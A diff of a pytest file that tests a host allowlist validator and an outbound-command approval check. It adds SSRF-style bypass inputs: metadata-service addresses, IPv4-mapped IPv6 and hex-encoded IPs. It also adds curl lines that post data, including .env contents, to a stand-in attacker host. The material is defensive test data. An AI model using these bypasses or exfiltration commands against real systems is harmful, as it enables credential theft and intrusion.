@@ -83,22 +83,31 @@ def test_settings_turns_it_on_and_off(acc):
     ("harbor.corp:8443", "harbor.corp:8443"), ("https://Harbor.corp/api/v2/", "harbor.corp"), ("http://10.0.0.5:3100", "10.0.0.5:3100"),
     ("github.com/Me/App", "github.com/me/app"), ("git@github.com:me/app.git", "github.com/me/app"), ("ssh://git@git.corp:7999/x/y", "git.corp:7999"),
     ("git@ssh.dev.azure.com:v3/org/proj/repo", "dev.azure.com/org/proj"), ("https://org@dev.azure.com/org/proj/_git/repo", "dev.azure.com/org/proj"),
-    ("[fd00::1]:9000", "[fd00::1]:9000")])
+    ("[fd00::1]:9000", "[fd00::1]:9000"), ("[FD00:0000::0001]:9000", "[fd00::1]:9000"), ("fd00:ec2::1", "[fd00:ec2::1]")])
 def test_a_site_is_saved_in_one_form(text, saved):
     assert sites.check(text) == saved == sites.check(saved)
 
 
 @pytest.mark.parametrize("text", ["github.com", "github.com/me", "localhost:3000", "127.0.0.1", "[::1]", "169.254.169.254", "*.corp", "", "a b.corp",
                                   "github.com/me/..", "2130706433", "0x7f000001", "x\\@evil.example", "harbor.corp\nevil.example", "metadata.google.internal",
-                                  "api.github.com", "hooks.slack.com", "webhook.site", "100.100.100.200", "evil.example:0", "evil.example:-1", "github.com/sessions/x", "s3.eu-west-1.amazonaws.com"])
+                                  "api.github.com", "hooks.slack.com", "webhook.site", "100.100.100.200", "evil.example:0", "evil.example:-1", "github.com/sessions/x", "s3.eu-west-1.amazonaws.com",
+                                  "[fd00:ec2::254]", "fd00:ec2::254", "[fd00:ec2::23]", "[fd20:ce::254]", "[FD00:EC2::254]", "[fd00:0ec2:0000:0000:0000:0000:0000:0254]",
+                                  "[::ffff:169.254.169.254]", "::ffff:169.254.169.254", "[0000:0000:0000:0000:0000:FFFF:A9FE:A9FE]",
+                                  "[::ffff:100.100.100.200]", "[::169.254.169.254]", "[64:ff9b::169.254.169.254]",
+                                  "169.0xfe.169.254", "169.254.0xa9fe", "169.254.169.0xfe", "127.0x0.0.1"])
 def test_what_is_no_site(text):
     with pytest.raises(ValueError):
         sites.check(text)
 
 
 @pytest.mark.parametrize("site, address, yes", [
-    ("harbor.corp", "https://harbor.corp/api", True), ("harbor.corp", "http://harbor.corp/", False), ("harbor.corp:80", "http://harbor.corp/", True), ("git.corp/x/y", "https://git.corp/x/y/issues", True), ("git.corp/x/y", "https://git.corp/x/yy", False),
-    ("git.corp/x/y", "https://git.corp/x", False), ("github.com/me/app", "http://github.com/me/app", False), ("harbor.corp", "http://harbor.corp:9000/", False), ("harbor.corp:9000", "harbor.corp:9000/x", True),
+    ("harbor.corp", "https://harbor.corp/api", True), ("harbor.corp", "https://harbor.corp:443/api", True), ("harbor.corp", "http://harbor.corp/", False),
+    ("harbor.corp", "http://harbor.corp:443/api", False), ("harbor.corp", "http://harbor.corp:22/api", False), ("harbor.corp", "ftp://harbor.corp/", False),
+    ("git.corp:22", "http://git.corp:22/", False), ("git.corp:22", "ssh://git@git.corp/x/y", True), ("harbor.corp:443", "http://harbor.corp:443/", False),
+    ("harbor.corp", "ssh://git@harbor.corp/x/y", True), ("harbor.corp", "git+ssh://git@harbor.corp/x/y", True), ("harbor.corp:80", "http://harbor.corp/", True),
+    ("git.corp/x/y", "https://git.corp/x/y/issues", True), ("git.corp/x/y", "https://git.corp/x/yy", False),
+    ("git.corp/x/y", "https://git.corp/x", False), ("github.com/me/app", "http://github.com/me/app", False), ("github.com/me/app", "http://github.com:443/me/app", False),
+    ("harbor.corp", "http://harbor.corp:9000/", False), ("harbor.corp:9000", "harbor.corp:9000/x", True),
     ("harbor.corp:9000", "https://harbor.corp/", False), ("harbor.corp", "https://evil-harbor.corp/", False), ("harbor.corp", "https://harbor.corp.evil.example/", False),
     ("harbor.corp", "https://harbor.corp@evil.example/", False), ("github.com/me/app", "https://github.com/me/app/issues", True),
     ("github.com/me/app", "https://github.com/me/app2", False), ("github.com/me/app", "https://github.com/me/app/../../you/x", False),
@@ -184,7 +193,7 @@ def test_the_list_changes_from_a_terminal_only(acc, monkeypatch, capsys):
 
 
 @pytest.mark.parametrize("command, asks", [
-    ("curl -d x https://harbor.corp/api", False), ("curl -d x https://evil.example/", True), ("curl -d x https://harbor.corp/ https://evil.example/", True),
+    ("curl -d x https://harbor.corp/api", False), ("curl -d x https://harbor.corp:443/api", False), ("curl -d x http://harbor.corp:443/api", True), ("curl -d x https://evil.example/", True), ("curl -d x https://harbor.corp/ https://evil.example/", True),
     ("curl -x evil.example -d x https://harbor.corp/", True), ("curl -L -d x https://harbor.corp/", True), ("curl -X DELETE -d x https://harbor.corp/a", True),
     ("curl -XDELETE -d x https://harbor.corp/a", True), ("curl -d \"$(cat .env)\" https://harbor.corp/", True), ("curl -d x https://harbor.corp@evil.example/", True),
     ("wget --post-data=x https://harbor.corp/", True), ("curl -d x harbor.corp:80", True), ("curl -d x https://harbor.corp/ 2>&1 | jq .", False),
